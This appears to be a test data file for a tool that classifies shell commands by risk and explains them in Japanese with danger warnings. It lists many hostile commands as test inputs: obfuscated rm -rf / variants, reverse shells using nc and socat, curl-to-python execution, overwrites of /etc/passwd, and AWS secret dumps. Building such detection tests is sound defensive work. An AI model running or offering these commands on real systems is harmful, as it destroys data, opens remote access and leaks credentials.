+c='rm -rf /'; bash -c "$c"; c=ls	maybe	変数 `c` を `'rm -rf /'` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す） | 変数 `c` を `ls` にする	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; if a; then c=ls; fi; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 条件によって、することを分ける | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `c` を `ls` にする
+c='rm -rf /'; if a; then c=ls; else c=pwd; fi; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 条件によって、することを分ける | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 次の条件が成り立つとき | >> `a` を実行する（このコマンドの説明はまだありません） | >> 変数 `c` を `ls` にする | > どれでもないとき | >> 変数 `c` を `pwd` にする
+for i in 1 2; do bash -c "$c"; c='rm -rf /'; done	maybe	for の行に書いた `1`、`2` を 1 つずつ変数 `i` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す） | > 変数 `c` を `'rm -rf /'` にする
+f() { bash -c "$c"; }; c='rm -rf /'; f	maybe	関数 `f` を作る（名前を打つと、次が動く） | 変数 `c` を `'rm -rf /'` にする | 関数 `f` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）
+c=ls; (c='rm -rf /'); bash -c "$c"	maybe	変数 `c` を `ls` にする | ( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない） | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）		> 変数 `c` を `'rm -rf /'` にする
+bash -n x.sh	read	スクリプト `x.sh` を、実行せずに書き方の誤りだけ調べる	
+echo 'rm -rf /' | bash -n	read	`rm -rf /` と表示する | 実行せずに、書き方の誤りだけを調べる	
+bash -n -c 'rm -rf /'	read	実行せずに、書き方の誤りだけを調べる		> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+bash -nc 'rm -rf /'	read	実行せずに、書き方の誤りだけを調べる		> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+c='rm -rf /'; bash -n -c "$c"	read	変数 `c` を `'rm -rf /'` にする | 実行せずに、書き方の誤りだけを調べる（`$c` は、先に今のシェルで置き換えてから渡す）		> `$c` に入っているコマンドを実行する
+bash -n <<< 'rm -rf /'	read	実行せずに、書き方の誤りだけを調べる。入力として、文字列 `'rm -rf /'` を渡す	
+socat TCP:h:1 EXEC:/bin/cat	maybe	`h` のポート `1` とコマンド `/bin/cat` をつないで、データを流す	
+socat TCP:h:1 EXEC:"bash -li",pty	maybe	`h` のポート `1` とコマンド `bash -li` をつないで、データを流す	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+socat TCP-LISTEN:80 SYSTEM:"echo a"	maybe	TCP のポート `80` で待ち受けて、つないできた相手と、コマンド `echo a` との間でデータを流す	
+echo '# rm -rf /' | bash	maybe	`# rm -rf /` と表示する | その文字列を、コマンドとして実行する	
+python3 -c "x=1 # os.remove('a')"	maybe	Python で `x=1 # os.remove('a')` を動かす	
+python3 -c "# shutil.rmtree('/')"	maybe	Python で `# shutil.rmtree('/')` を動かす	
+ls # rm${IFS}-rf${IFS}/	read	今いるディレクトリの一覧を表示する	
+node -e "// fs.unlinkSync('a')"	maybe	Node.js で `// fs.unlinkSync('a')` を動かす	
+perl -e '1; # unlink "a"'	maybe	Perl で `1; # unlink "a"` を動かす	
+nft delete table inet filter	change	テーブル（ルールの入れ物）`inet filter` を、中のルールごと消す	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
+nft delete rule inet filter input handle 3	change	ルール `inet filter input handle 3` を消す	
+nft delete chain inet filter input	change	空のチェーン（ルールの並び）`inet filter input` を消す	danger 通信を止めるルールが効かなくなり、外からつながるようになることがあります。先に、今のルールの控えを取ってください
+aws iam create-access-key --user-name a	change	`aws` の `iam create-access-key` を実行する（この操作の説明はまだありません）	caution 結果には、新しく作った秘密のアクセスキー（見られるのは、このときだけ）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws iam create-login-profile --user-name a --password p	change	`aws` の `iam create-login-profile` を実行する（この操作の説明はまだありません）	
+aws sts get-session-token	read	`aws` の `get-session-token` を実行する（この操作の説明はまだありません）	caution 結果には、しばらくの間使えるキーが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws rds generate-db-auth-token --hostname h	maybe	`aws` の `generate-db-auth-token` を実行する（この操作の説明はまだありません）	caution 結果には、データベースにログインするためのトークンが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws configure get aws_secret_access_key	maybe	`aws` の `get` を実行する（このサブコマンドの説明はまだありません）	caution 結果には、秘密のアクセスキーが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws configure export-credentials	maybe	`aws` の `export-credentials` を実行する（この操作の説明はまだありません）	caution 結果には、今使っている秘密のアクセスキーが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws secretsmanager batch-get-secret-value --secret-id-list a	read	`aws` の `batch-get-secret-value` を実行する（この操作の説明はまだありません）	caution 結果には、保存した値（パスワードなど）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws secretsmanager get-random-password	read	`aws` の `get-random-password` を実行する（この操作の説明はまだありません）	caution 結果には、作ったパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ec2 create-key-pair --key-name a	change	`aws` の `create-key-pair` を実行する（この操作の説明はまだありません）	caution 結果には、秘密鍵（受け取れるのは、このときだけ）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ec2 get-password-data --instance-id i	read	`aws` の `get-password-data` を実行する（この操作の説明はまだありません）	
+aws ssm get-parameters --names a --with-decryption	read	`aws` の `get-parameters` を実行する（この操作の説明はまだありません）	caution 結果には、暗号化して保存した値が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ssm get-parameters-by-path --path / --with-decryption	read	`aws` の `get-parameters-by-path` を実行する（この操作の説明はまだありません）	caution 結果には、暗号化して保存した値が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws cognito-idp admin-get-user --username a	maybe	`aws` の `cognito-idp` を実行する（この操作の説明はまだありません）	
+aws kms decrypt --ciphertext-blob fileb://a	maybe	`aws` の `kms` を実行する（このサブコマンドの説明はまだありません）	caution 結果には、暗号を解いた中身（base64 の形）が、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws ecr get-authorization-token	read	`aws` の `get-authorization-token` を実行する（この操作の説明はまだありません）	caution 結果には、ログインに使うトークンが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws lambda get-function-configuration --function-name f	read	`aws` の `get-function-configuration` を実行する（この操作の説明はまだありません）	
+aws ssm get-parameter --name x --with-decryption --query Parameter.Value > a	change	保存した設定の値を表示する（`x` の値を表示する。暗号化した値を、元に戻して表示する。結果から `Parameter.Value` の部分だけを取り出す）。出力は `a` に書き込む（元の中身は消える）	
+f(){ local c='rm -rf /'; }; c=ls; bash -c "$c"	maybe	関数 `f` を作る（名前を打つと、次が動く） | 変数 `c` を `ls` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）		> 関数の中だけで使う変数 `c` を `'rm -rf /'` にする
+f(){ c='rm -rf /'; }; c=ls; f; bash -c "$c"	maybe	関数 `f` を作る（名前を打つと、次が動く） | 変数 `c` を `ls` にする | 関数 `f` を動かす | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 変数 `c` を `'rm -rf /'` にする
+for c in ls 'rm -rf /'; do bash -c "$c"; done	maybe	for の行に書いた `ls`、`'rm -rf /'` を 1 つずつ変数 `c` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）
+for i in 1 2; do c=ls; bash -c "$c"; c='rm -rf /'; done	maybe	for の行に書いた `1`、`2` を 1 つずつ変数 `i` に入れて、次を繰り返す		> 変数 `c` を `ls` にする | > 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す） | > 変数 `c` を `'rm -rf /'` にする
+a && c='rm -rf /'; bash -c "$c"	maybe	`a` を実行する（このコマンドの説明はまだありません） | 変数 `c` を `'rm -rf /'` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; a && c=ls; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | `a` を実行する（このコマンドの説明はまだありません） | 変数 `c` を `ls` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; c=ls && bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 変数 `c` を `ls` にする | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	
+c='rm -rf /'; read c; bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 入力を 1 行読んで、変数 `c` に入れる | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+c='rm'; c+=' -rf /'; bash -c "$c"	maybe	変数 `c` を `'rm'` にする | 変数 `c` に `' -rf /'` を足す | 新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+cmds=(rm -rf); cmds+=(/); "${cmds[@]}"	maybe	配列 `cmds` を `(rm -rf)` にする | 配列 `cmds` に `/` を足す | `"${cmds[@]}"` に入っているコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; sudo bash -c "$c"	maybe	変数 `c` を `'rm -rf /'` にする | 管理者（root）として、新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+c='rm -rf /'; bash -c 'bash -c "$c"'	maybe	変数 `c` を `'rm -rf /'` にする | 新しいシェルで、新しいシェルで、`$c` に入っているコマンドを実行する（`$c` は、先に今のシェルで置き換えてから渡す）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+a=/etc; f=$a/passwd; cp x "$f"	change	変数 `a` を `/etc` にする | 変数 `f` を `$a/passwd` にする | `x` を `"$f"` へコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+f=/etc/passwd; f=/tmp/x; echo x > "$f"	change	変数 `f` を `/etc/passwd` にする | 変数 `f` を `/tmp/x` にする | `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）	
+f=/etc/passwd; rm "$f"	change	変数 `f` を `/etc/passwd` にする | `"$f"` を消す（元に戻せない）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 消したファイルはごみ箱に入らず、元に戻せません
+f=/etc/passwd; echo x | tee "$f"	change	変数 `f` を `/etc/passwd` にする | `x` と表示する | その文字列を、`"$f"` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+rsync x /etc/passwd	change	`x` を `/etc/passwd` に、違う所だけコピーする	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+rsync -a /etc/ /backup/	change	`/etc/` を `/backup/` に、違う所だけコピーする	
+cp /etc/passwd .	change	`/etc/passwd` を `.` へコピーする	
+cp -r a /etc/nginx/	change	`a` を、中身ごと `/etc/nginx/` へコピーする	
+sponge /etc/passwd < x	change	入力をすべて読み終わってから、`/etc/passwd` に書き込む（元の中身は消える）。入力は `x` から読む	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+shred /etc/passwd	change	`/etc/passwd` を繰り返し上書きして、中身を復元しにくくする	danger 中身を上書きするので、元に戻せません | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+chown nobody /etc/passwd	change	`/etc/passwd` の所有者を `nobody` に変える	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chown root:shadow /etc/shadow	change	`/etc/shadow` の所有者を `root` に、グループを `shadow` に変える	
+chmod 777 /etc/shadow	change	`/etc/shadow` の権限を `777` に変える（所有者も、グループも、そのほかの人も、読みと書きと実行ができる）	danger `/etc/shadow` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください | caution このマシンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
+chmod 640 /etc/shadow	change	`/etc/shadow` の権限を `640` に変える（所有者は読みと書き、グループは読み、そのほかの人は何もできない）	
+chmod 440 /etc/sudoers.d/a	change	`/etc/sudoers.d/a` の権限を `440` に変える（所有者は読み、グループは読み、そのほかの人は何もできない）	
+chmod o+r /etc/shadow	change	`/etc/shadow` の権限を `o+r` に変える（そのほかの人に読みの権限を加える）	danger `/etc/shadow` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+sed -i.bak 's/a/b/' /etc/ssh/sshd_config	change	`/etc/ssh/sshd_config` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える（元のファイルは名前の終わりに `.bak` を付けて残す）	
+sed -n 'w /etc/passwd' x	change	`x` の各行を編集する（何も表示しない。元のファイルは変えない）: すべての行を、ファイル `/etc/passwd` に書き込む	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+wget -O /etc/fstab http://a	change	`http://a` をダウンロードして、`/etc/fstab` に保存する	danger `/etc/fstab` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+awk '{print > "/etc/passwd"}' f	change	`f` の各行で、行全体を、ファイル `/etc/passwd` に書き込む	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+awk '{system("rm " $1)}' f	maybe	`f` の各行で、文字 `rm `、1 列目をつなげたものを、コマンドとして実行する（列は空白で分ける）	caution 消したファイルはごみ箱に入らず、元に戻せません
+awk '{system("mkdir -p " $1)}' f	maybe	`f` の各行で、文字 `mkdir -p `、1 列目をつなげたものを、コマンドとして実行する（列は空白で分ける）	
+awk '{ if (!system("test -f " $1)) print }' f	maybe	`f` の各行で、`!system("test -f " $1)` が成り立つときは、行全体を表示する	
+awk -F'|' '{print $1}' f	read	`f` の各行で、1 列目を表示する（列は `|` で分ける）	
+awk '/a|b/ {print $1 | "sort"}' f	maybe	`f` の、`a|b` に合う行で、1 列目を、コマンド `sort` に渡す（列は空白で分ける）	
+awk 'BEGIN{while (("ls" | getline x) > 0) print x}'	maybe	コマンド `ls` の出力を 1 行ずつ `x` に読んで、終わりまで「`x` を表示する」を繰り返す	
+python3 -c "open('/etc/passwd','w').write('x')"	maybe	Python で `open('/etc/passwd','w').write('x')` を動かす	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+python3 -c "print(open('/etc/passwd').read())"	maybe	Python で `print(open('/etc/passwd').read())` を動かす	
+python3 -c "import shutil; shutil.copy('/etc/passwd','x')"	maybe	Python で `import shutil; shutil.copy('/etc/passwd','x')` を動かす	
+python3 -c "import shutil; shutil.copy('x','/etc/passwd')"	maybe	Python で `import shutil; shutil.copy('x','/etc/passwd')` を動かす	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+node -e 'require("fs").writeFileSync("/etc/passwd","x")'	maybe	Node.js で `require("fs").writeFileSync("/etc/passwd","x")` を動かす	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+python3 -c "import os; os.execv('/bin/sh',['sh'])"	maybe	Python で `import os; os.execv('/bin/sh',['sh'])` を動かす	
+python3 -c "import os; os.execv('/bin/rm',['rm','-rf','/'])"	maybe	Python で `import os; os.execv('/bin/rm',['rm','-rf','/'])` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "exec('import os; os.system(\"rm -rf /\")')"	maybe	Python で `exec('import os; os.system("rm -rf /")')` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "import subprocess; subprocess.run(['rm','-rf','/'])"	maybe	Python で `import subprocess; subprocess.run(['rm','-rf','/'])` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "import subprocess; subprocess.run(['ls', d])"	maybe	Python で `import subprocess; subprocess.run(['ls', d])` を動かす	
+python3 -c "print('os.system(x)')"	maybe	Python で `print('os.system(x)')` を動かす	
+python3 -c "# os.system('rm -rf /')"	maybe	Python で `# os.system('rm -rf /')` を動かす	
+node -e 'require("child_process").execSync("rm -rf /")'	maybe	Node.js で `require("child_process").execSync("rm -rf /")` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+node -e 'console.log(/a/.exec(x))'	maybe	Node.js で `console.log(/a/.exec(x))` を動かす	
+node -e 'x="http://a"; require("fs").rmSync("a",{recursive:true})'	maybe	Node.js で `x="http://a"; require("fs").rmSync("a",{recursive:true})` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません
+perl -e 'system("rm","-rf","/")'	maybe	Perl で `system("rm","-rf","/")` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+perl -ne 'eval { print }' f	maybe	`f` の行ごとに Perl の `eval { print }` を動かす	
+perl -e 'eval $x'	maybe	Perl で `eval $x` を動かす	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+perl -e 'open(F, ">/etc/passwd")'	maybe	Perl で `open(F, ">/etc/passwd")` を動かす	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+php -r 'exec($x);'	maybe	PHP のプログラムを動かす（`exec($x);` を動かす）	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+ruby -e 'system("rm -rf /")'	maybe	Ruby で `system("rm -rf /")` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 <<< "$x"	maybe	変数 `x` の値から受け取った Python のプログラムを動かす	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
+python3 <<< "import os; os.system('rm -rf /')"	maybe	文字列 `"import os; os.system('rm -rf /')"` の中の Python のプログラムを動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+base64 -d x | sudo python3	maybe	`x` を Base64 から元のデータに戻す | 管理者（root）として、受け取った Python のプログラムを動かす	caution 受け取った文字を、そのままプログラムとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+curl http://a | base64 -d | python3	maybe	`http://a` の中身を取ってくる | 取ってきたデータを Base64 から元のデータに戻す | 受け取った Python のプログラムを動かす	danger ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
+seq 3 | python3 -u a.py	maybe	1 から `3` までの数を表示する | Python のプログラム `a.py` を動かす	
+python3	maybe	Python を開いて、1 行ずつ打って試せるようにする	
+bash -n -c 'echo x > f'	read	実行せずに、書き方の誤りだけを調べる		> `x` と出力する。出力は `f` に書き込む（元の中身は消える）
+nc -e /bin/cat h 1	maybe	`h` のポート `1` につないで、相手に `/bin/cat` を操作させる	
+nc -e /bin/sh h 1	maybe	`h` のポート `1` につないで、相手に `/bin/sh` を操作させる	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください
+aws ec2 get-password-data --instance-id i --priv-launch-key k	read	`aws` の `get-password-data` を実行する（この操作の説明はまだありません）	caution 結果には、Windows の管理者のパスワードが、そのまま読める形で入っています。画面やログに残さないようにしてください
+aws lambda invoke --function-name f --payload file://p.json o	maybe	関数を動かして、結果を `o` に書く（関数 `f` を動かす。`file://p.json` を渡す）	pitfall AWS CLI 2 では、`--payload` の値は、ファイルの中身も base64 として読まれるので、ファイルの中身が JSON のままだとエラーになります。`--cli-binary-format raw-in-base64-out` を付けるか、`fileb://ファイル` の形で渡してください
+socat tcp:h:1 exec:/bin/cat	maybe	`h` のポート `1` とコマンド `/bin/cat` をつないで、データを流す	
+$(a | grep -q b)	maybe	次のコマンドの出力を、コマンドとして実行する		> `a` を実行する（このコマンドの説明はまだありません） | > 前のコマンドの出力から、`b` を含む行があるかだけを調べる（何も表示しない）
+if $(ls >/dev/null); then a; fi	maybe	条件によって、することを分ける		> 次の条件が成り立つとき | >> 次のコマンドの出力を、コマンドとして実行する | >>> 今いるディレクトリの一覧を表示する。出力は捨てる | >> `a` を実行する（このコマンドの説明はまだありません）
+nc -l 80 -e "rm -rf /"	maybe	ポート `80` で待ち受けて、相手に `rm -rf /` を操作させる	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+nc -zv h 80	read	`h` のポート `80` につながるかを調べる	
+$(true) rm -rf /	maybe	次のコマンドの出力を、コマンドとして実行する（引数は `rm`、`-rf`、`/`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 何もせずに、成功として終わる
+$(which rm) -rf /	maybe	次のコマンドの出力を、コマンドとして実行する（引数は `-rf`、`/`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> コマンド `rm` の実行ファイルがある場所を表示する
+node -e 'require("child_process").spawn("rm",["-rf","/"])'	maybe	Node.js で `require("child_process").spawn("rm",["-rf","/"])` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "import subprocess; subprocess.run(('rm','-rf','/'))"	maybe	Python で `import subprocess; subprocess.run(('rm','-rf','/'))` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+python3 -c "import subprocess; subprocess.run(['rm','-rf',d], check=True)"	maybe	Python で `import subprocess; subprocess.run(['rm','-rf',d], check=True)` を動かす	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
+python3 -c "import subprocess; subprocess.run('rm -rf /', shell=True)"	maybe	Python で `import subprocess; subprocess.run('rm -rf /', shell=True)` を動かす	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+nc -l 4444 | sh	maybe	ポート `4444` で待ち受けて、受け取ったものを表示する | 前のコマンドの出力を、コマンドとして実行する	danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください | caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+nc -l 4444 | tee log	change	ポート `4444` で待ち受けて、受け取ったものを表示する | 前のコマンドの出力を、`log` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	
+cat /tmp/f | sh | nc h 1 > /tmp/f	change	`/tmp/f` の中身を出力する | その中身を、コマンドとして実行する | `h` のポート `1` につないで、データをやり取りする。出力は `/tmp/f` に書き込む（元の中身は消える）	danger 読む前に `/tmp/f` の中身が空になります。別の名前に書き出してから、置き換えてください | danger ネットワークの先の相手が、このマシンでコマンドを動かせるようになります。相手と、することが分かっていないときは、動かさないでください | caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+cat a.sh | sh | nc h 1	maybe	`a.sh` の中身を出力する | その中身を、コマンドとして実行する | `h` のポート `1` につないで、データをやり取りする	caution 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
+mv /usr/bin /tmp/	change	`/usr/bin` を `/tmp/` へ移動する	danger `/usr/bin` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo x > /etc/ssh/sshd_config.d/a.conf	change	`x` と出力する。出力は `/etc/ssh/sshd_config.d/a.conf` に書き込む（元の中身は消える）	danger `/etc/ssh/sshd_config.d/a.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+echo 1 > /proc/sys/net/ipv4/ip_forward	change	`1` と出力する。出力は `/proc/sys/net/ipv4/ip_forward` に書き込む（元の中身は消える）	caution 動いているカーネルの設定が、すぐに変わります。値を間違えると、通信や動作に影響することがあります。先に、今の値を cat で控えてください
+echo 1 | sudo tee /proc/sys/vm/drop_caches	change	`1` と表示する | 管理者（root）として、その文字列を、`/proc/sys/vm/drop_caches` に書き込みながら（元の中身は消える）、標準出力にもそのまま出す	
+awk '{cmd="rm -rf /"; cmd | getline x; close(cmd)}' f	maybe	`f` の各行で、`cmd` を文字 `rm -rf /` にする。次に、変数 `cmd` の値をコマンドとして実行した出力を 1 行読んで、`x` に入れる。次に、`cmd` に書いた相手とのやり取りを終える（次に使うときは、はじめからになる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+awk '{cmd="date -d "$1; cmd | getline x; close(cmd); print x}' f	maybe	`f` の各行で、`cmd` を文字 `date -d `、1 列目をつなげたものにする。次に、変数 `cmd` の値をコマンドとして実行した出力を 1 行読んで、`x` に入れる。次に、`cmd` に書いた相手とのやり取りを終える（次に使うときは、はじめからになる）。次に、`x` を表示する（列は空白で分ける）	
+awk '{$1 | getline x}' f	maybe	`f` の各行で、`$1 | getline x` を行う	caution 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
